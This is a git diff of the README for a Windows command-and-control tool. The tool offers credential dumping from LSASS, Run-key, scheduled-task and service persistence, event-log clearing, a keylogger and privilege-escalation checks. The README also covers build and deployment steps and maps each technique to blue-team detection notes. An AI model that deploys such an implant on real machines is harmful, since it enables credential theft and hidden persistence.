@@ -1,26 +1,26 @@
 # s0P0wn3d
 
-C2 (Command & Control) tool written in C. Agent targets Windows, controller runs on any platform.
+C2 (Command & Control) tool written in C. Agent targets Windows, controller runs on any platform (Linux, macOS, Windows).
 
 ## Architecture
 
 ```
-┌────────────────┐         HTTP/8080          ┌────────────────┐
-│   Controller   │◄──────────────────────────►│     Agent      │
-│  (Linux/macOS) │   RSA-2048 + AES-256-CBC   │   (Windows)    │
-└────────────────┘                            └────────────────┘
++----------------+         HTTP/8080          +----------------+
+|   Controller   |<-------------------------->|     Agent      |
+| (any platform) |   RSA-2048 + AES-256-CBC   |   (Windows)    |
++----------------+                            +----------------+
      CLI input                                   beacon loop
      session mgmt                                shell, creds,
      dump storage                                persist, loot,
-                                                 keylog, rdp...
+     HTTP server (threaded)                      keylog, rdp...
 ```
 
 **Protocol flow:**
-1. Agent → `GET /key` → receives RSA-2048 public key (base64)
-2. Agent → `POST /handshake` → sends AES-256 session key (RSA encrypted)
-3. Agent → `GET /ping` → receives encrypted command (AES-256-CBC)
-4. Agent → `POST /result` → sends encrypted output
-5. Agent → `POST /dump` → sends encrypted LSASS memory dump
+1. Agent -> `GET /key` -> receives RSA-2048 public key (base64)
+2. Agent -> `POST /handshake` -> sends AES-256 session key (RSA encrypted)
+3. Agent -> `GET /ping` -> receives encrypted command (AES-256-CBC)
+4. Agent -> `POST /result` -> sends encrypted output
+5. Agent -> `POST /dump` -> sends encrypted LSASS memory dump
 
 ## Milestones
 
@@ -31,47 +31,53 @@ C2 (Command & Control) tool written in C. Agent targets Windows, controller runs
 | M2 | RSA-2048 OAEP key exchange + AES-256-CBC encryption | T1573 |
 | M3 | LSASS memory dump (credential extraction) | T1003.001 |
 | M4 | Registry Run key, Scheduled Task, Watchdog service, Event log cleaning | T1547.001, T1053.005, T1543.003, T1070.004 |
-| M5 | RDP control, file discovery, keylogger | T1021.001, T1083, T1005, T1056.001 |
+| M5 | RDP control, file discovery, keylogger, privesc scanner | T1021.001, T1083, T1005, T1056.001, T1574.009, T1548.002 |
 
 ## Project Structure
 
 ```
 s0p0wn3d/
-├── agent/
-│   ├── main.c          Entry point, beacon loop, command dispatcher
-│   ├── shell.c/.h      Persistent cmd.exe /k session (pipes)
-│   ├── memdump.c/.h    LSASS process memory dump (ReadProcessMemory)
-│   ├── persist.c/.h    Registry Run key + Scheduled Task
-│   ├── stealth.c/.h    Event log cleaning (PowerShell)
-│   ├── rdp.c/.h        RDP enable/disable (registry + firewall)
-│   ├── loot.c/.h       Recursive file discovery
-│   └── keylog.c/.h     Low-level keyboard hook (SetWindowsHookEx)
-├── controller/
-│   ├── main.c          HTTP server, CLI, crypto, dump reception
-│   └── session.c/.h    Session table management
-├── shared/
-│   ├── protocol.h      Constants, endpoints, command definitions
-│   ├── http.c/.h       Minimal HTTP client/server
-│   ├── crypto.c/.h     RSA-2048 OAEP + AES-256-CBC (OpenSSL 3)
-│   └── cJSON.c/.h      JSON parser (cJSON v1.7.17)
-└── Makefile
+|-- agent/
+|   |-- main.c          Entry point, beacon loop, command dispatcher
+|   |-- shell.c/.h      Persistent cmd.exe /k session (pipes + PeekNamedPipe)
+|   |-- memdump.c/.h    LSASS process memory dump (ReadProcessMemory)
+|   |-- persist.c/.h    Registry Run key + Scheduled Task
+|   |-- stealth.c/.h    Event log cleaning (PowerShell)
+|   |-- rdp.c/.h        RDP enable/disable (registry + firewall)
+|   |-- loot.c/.h       Recursive file discovery
+|   |-- keylog.c/.h     Low-level keyboard hook (SetWindowsHookEx)
+|   |-- privesc.c/.h    Privilege escalation scanner (token, services, UAC)
+|   |-- watchdog.c      Watchdog service (restarts agent if killed)
+|-- controller/
+|   |-- main.c          HTTP server (threaded), CLI, crypto, dump reception
+|   |-- session.c/.h    Session table management
+|-- shared/
+|   |-- protocol.h      Constants, endpoints, command definitions
+|   |-- http.c/.h       Minimal HTTP client/server
+|   |-- crypto.c/.h     RSA-2048 OAEP + AES-256-CBC (OpenSSL 3)
+|   |-- cJSON.c/.h      JSON parser (cJSON v1.7.17)
+|-- build.sh            Build script for Windows (MSYS2 MINGW64)
+|-- Makefile            Build system (cross-compile from Linux/macOS)
 ```
 
 ## Prerequisites
 
-### Controller (Linux / macOS)
+### Controller (Linux / macOS / Windows)
 
 ```bash
 # macOS
 brew install openssl@3
 
-# Debian/Ubuntu
+# Debian/Ubuntu/Kali
 sudo apt install libssl-dev
+
+# Windows (MSYS2 MINGW64)
+pacman -S mingw-w64-x86_64-gcc mingw-w64-x86_64-openssl
 ```
 
-### Agent (Windows — build on the target or cross-compile)
+### Agent (Windows)
 
-**Option A — Build directly on Windows with MSYS2:**
+**Option A -- Build on Windows with MSYS2 (recommended):**
 
 ```bash
 # Install MSYS2 from https://www.msys2.org
@@ -79,34 +85,44 @@ sudo apt install libssl-dev
 pacman -S mingw-w64-x86_64-gcc mingw-w64-x86_64-openssl
 ```
 
-**Option B — Cross-compile from Linux:**
+**Option B -- Cross-compile from Linux:**
 
 ```bash
-# Debian/Ubuntu
 sudo apt install gcc-mingw-w64-x86-64 libssl-dev
 ```
 
 ## Build
 
+### Quick build (Windows/MSYS2)
+
 ```bash
-# Clone
 git clone https://github.com/SmilyTheOne/s0p0wn3d.git
-cd s0p0wn3d
-git checkout dev
-
-# Build controller (macOS/Linux)
-make controller
-
-# Build agent (on Windows/MSYS2 or cross-compile)
-make agent
-
-# Build both
-make all
+cd s0p0wn3d && git checkout dev
+bash build.sh all    # builds controller + agent + watchdog
 ```
 
-### Manual build (without Make)
+### Makefile (Linux/macOS cross-compile)
 
-**Controller (macOS with Homebrew OpenSSL):**
+```bash
+make controller    # Build controller (native)
+make agent         # Build agent (MinGW cross-compile)
+make all           # Build both
+make clean         # Remove artifacts
+```
+
+### Manual build
+
+**Controller (Linux):**
+
+```bash
+gcc -Wall -Wextra -std=c11 -I. -O2 \
+    -o controller/s0p0wn3d_controller \
+    controller/main.c controller/session.c \
+    shared/http.c shared/crypto.c shared/cJSON.c \
+    -lpthread -lssl -lcrypto
+```
+
+**Controller (macOS with Homebrew):**
 
 ```bash
 gcc -Wall -Wextra -std=c11 -I. \
@@ -134,29 +150,44 @@ gcc -Wall -Wextra -std=c11 -I. -O2 \
 ### 1. Start the controller
 
 ```bash
-./controller/s0p0wn3d_controller
+./controller/s0p0wn3d_controller      # Linux/macOS
+./controller/s0p0wn3d_controller.exe   # Windows/MSYS2
 ```
 
 ```
-[controller] ═══════════════════════════════════════════
-[controller]  s0P0wn3d C2 Server
-[controller] ═══════════════════════════════════════════
++==========================================================+
+|   s0P0wn3d C2 Controller -- M5 (Extended)                |
++==========================================================+
 [controller] listening on 0.0.0.0:8080
-[controller] RSA-2048 key pair generated
+[controller] crypto: RSA-2048-OAEP + AES-256-CBC
+[controller] type 'help' for commands
+
 s0p0wn3d>
 ```
 
-### 2. Deploy and run the agent on Windows
+The HTTP server runs in a background thread -- the CLI is always responsive.
 
-Copy `s0p0wn3d_agent.exe` to the target machine and execute it.
-The agent will automatically:
-- Connect to the controller at `127.0.0.1:8080` (configurable in `protocol.h`)
-- Perform the RSA/AES handshake
+### 2. Start the agent
+
+In a separate terminal (or on another machine):
+
+```bash
+./agent/s0p0wn3d_agent.exe
+```
+
+The agent will:
+- Connect to the controller at `C2_HOST:C2_PORT` (default `127.0.0.1:8080`)
+- Perform the RSA/AES handshake automatically
 - Start the beacon loop (polls every 5 seconds)
 
-### 3. Controller commands
+You should see in the controller:
+```
+[controller] 127.0.0.1 -> GET /key
+[session] new agent registered: pending
+[controller] 127.0.0.1 -> POST /handshake (key idx=0)
+```
 
-Once an agent connects, use the CLI to send commands:
+### 3. Controller commands
 
 #### Shell
 
@@ -168,7 +199,9 @@ Once an agent connects, use the CLI to send commands:
 ```
 s0p0wn3d> whoami
 [controller] queued: shell "whoami" (seq 1)
-  └─ Output: desktop-abc\admin
+  +-- output ----------------------------------------
+  | desktop-abc\admin
+  +-------------------------------------------------
 ```
 
 #### Reconnaissance
@@ -181,15 +214,12 @@ s0p0wn3d> whoami
 
 ```
 s0p0wn3d> info
-  └─ user: admin
-     os: Windows 10.0 (build 19045)
-     pid: 4832
-     persist: runkey+task
-
-s0p0wn3d> loot
-  └─ C:\Users\admin\Documents\passwords.kdbx (2048 bytes)
-     C:\Users\admin\.ssh\id_rsa.pem (1679 bytes)
-     --- 2 files found ---
+  +-- output ----------------------------------------
+  | user: admin
+  | os: Windows 10.0 (build 19045)
+  | pid: 4832
+  | persist: runkey+task
+  +-------------------------------------------------
 ```
 
 #### Credential Access
@@ -197,12 +227,6 @@ s0p0wn3d> loot
 | Command | Description |
 |---------|-------------|
 | `creds` | Dump LSASS process memory (requires admin/SYSTEM) |
-
-```
-s0p0wn3d> creds
-  └─ creds: lsass dump sent (4521984 bytes)
-[controller] dump saved: dumps/lsass_agent_20261129_1430.bin
-```
 
 Dumps are saved in the `dumps/` directory on the controller.
 
@@ -214,14 +238,6 @@ Dumps are saved in the `dumps/` directory on the controller.
 | `unpersist` | Remove all persistence mechanisms |
 | `watchdog` | Install the watchdog service (auto-restart) |
 | `watchdog_stop` | Uninstall the watchdog service |
-
-```
-s0p0wn3d> persist
-  └─ persist: enabled (runkey + scheduled task)
-
-s0p0wn3d> unpersist
-  └─ unpersist: removed (runkey + task)
-```
 
 #### Stealth
 
@@ -242,10 +258,13 @@ Targeted Event IDs:
 | `rdp_on` | Enable Remote Desktop (registry + firewall rule) |
 | `rdp_off` | Disable Remote Desktop |
 
-```
-s0p0wn3d> rdp_on
-  └─ rdp: enabled (port 3389 open)
-```
+#### Privilege Escalation
+
+| Command | Description |
+|---------|-------------|
+| `privesc` | Scan for local privilege escalation vectors |
+
+Checks: token privileges (SeDebug, SeImpersonate...), unquoted service paths, AlwaysInstallElevated, UAC configuration, writable PATH directories.
 
 #### Keylogger
 
@@ -257,13 +276,13 @@ s0p0wn3d> rdp_on
 
 ```
 s0p0wn3d> keylog_start
-  └─ keylog: started
+  | keylog: started
 
 s0p0wn3d> keylog_read
-  └─ admin[TAB]P@ssw0rd123[ENTER]
+  | admin[TAB]P@ssw0rd123[ENTER]
 
 s0p0wn3d> keylog_stop
-  └─ keylog: stopped
+  | keylog: stopped
 ```
 
 #### Session Management
@@ -277,32 +296,34 @@ s0p0wn3d> keylog_stop
 
 ## Configuration
 
-Edit `shared/protocol.h` to change:
+Edit `shared/protocol.h` before building:
 
 ```c
-#define C2_HOST       "127.0.0.1"   // Controller IP
+#define C2_HOST       "127.0.0.1"   // Controller IP (agent connects here)
 #define C2_PORT       8080          // Controller port
 #define POLL_INTERVAL 5             // Beacon interval (seconds)
 ```
 
-Rebuild after changing.
+For remote deployment, set `C2_HOST` to the controller machine's IP.
 
 ## MITRE ATT&CK Mapping
 
-| Technique | ID | Implementation |
-|-----------|----|----------------|
-| Application Layer Protocol: Web | T1071.001 | HTTP beacon (GET/POST) |
-| Command and Scripting Interpreter: Windows Command Shell | T1059.003 | Persistent cmd.exe /k |
-| Encrypted Channel | T1573 | RSA-2048 OAEP + AES-256-CBC |
-| OS Credential Dumping: LSASS Memory | T1003.001 | ReadProcessMemory on lsass.exe |
-| Boot/Logon Autostart: Registry Run Keys | T1547.001 | HKCU Run key |
-| Scheduled Task | T1053.005 | schtasks /Create /SC ONLOGON |
-| Create or Modify System Process: Windows Service | T1543.003 | Watchdog service |
-| Indicator Removal: Clear Windows Event Logs | T1070.004 | Selective event removal |
-| Remote Services: Remote Desktop Protocol | T1021.001 | Registry + firewall |
-| File and Directory Discovery | T1083 | Recursive file scan |
-| Data from Local System | T1005 | Interesting file listing |
-| Input Capture: Keylogging | T1056.001 | SetWindowsHookEx WH_KEYBOARD_LL |
+| Technique | ID | Implementation | Blue Team Note |
+|-----------|----|----------------|----------------|
+| Application Layer Protocol: Web | T1071.001 | HTTP beacon (GET/POST) | Monitor for periodic HTTP traffic to non-standard ports (Sysmon Event ID 3). Inspect User-Agent strings and POST body entropy for anomalies. |
+| Command and Scripting Interpreter: Windows Command Shell | T1059.003 | Persistent cmd.exe /k | Alert on cmd.exe spawned as a child of an unsigned or unusual parent process (Sysmon Event ID 1, field ParentImage). |
+| Encrypted Channel | T1573 | RSA-2048 OAEP + AES-256-CBC | High-entropy HTTP bodies on a non-TLS port are suspicious. Use Zeek/Suricata to flag base64-heavy POST traffic on port 8080. |
+| OS Credential Dumping: LSASS Memory | T1003.001 | ReadProcessMemory on lsass.exe | Enable Credential Guard. Alert on processes opening lsass.exe with PROCESS_VM_READ (Sysmon Event ID 10, TargetImage: lsass.exe). |
+| Boot/Logon Autostart: Registry Run Keys | T1547.001 | HKCU Run key | Monitor HKCU\...\Run for new values (Sysmon Event ID 13). Audit with Autoruns. |
+| Scheduled Task | T1053.005 | schtasks /Create /SC ONLOGON | Alert on schtasks.exe /Create invocations (Security Event ID 4698). Review tasks with ONLOGON triggers. |
+| Create or Modify System Process: Windows Service | T1543.003 | Watchdog service | Monitor for new service installations (System Event ID 7045). Flag services running from non-standard paths. |
+| Indicator Removal: Clear Windows Event Logs | T1070.004 | Selective event removal | Alert on Security Event ID 1102 (audit log cleared). Use a SIEM to forward logs in real time so local deletion does not erase the central copy. |
+| Remote Services: Remote Desktop Protocol | T1021.001 | Registry + firewall | Monitor changes to fDenyTSConnections registry value (Sysmon Event ID 13) and new firewall rules (netsh advfirewall). |
+| File and Directory Discovery | T1083 | Recursive file scan | High-volume FindFirstFile/FindNextFile calls are unusual. EDR can flag rapid directory traversal from a single process. |
+| Data from Local System | T1005 | Interesting file listing | Monitor for access to sensitive file paths (.ssh/*, *.kdbx, browser profile directories) by non-standard processes. |
+| Input Capture: Keylogging | T1056.001 | SetWindowsHookEx WH_KEYBOARD_LL | Detect SetWindowsHookEx calls with WH_KEYBOARD_LL from unsigned binaries (ETW provider Microsoft-Windows-Win32k). |
+| Hijack Execution Flow: Unquoted Service Path | T1574.009 | Service path enumeration | Audit services with `sc qc` for unquoted paths containing spaces. Fix by quoting ImagePath in the registry. |
+| Abuse Elevation Control: AlwaysInstallElevated | T1548.002 | Registry check HKCU+HKLM | Monitor for AlwaysInstallElevated=1 via GPO audit. Disable both HKCU and HKLM keys. |
 
 ## Disclaimer
 
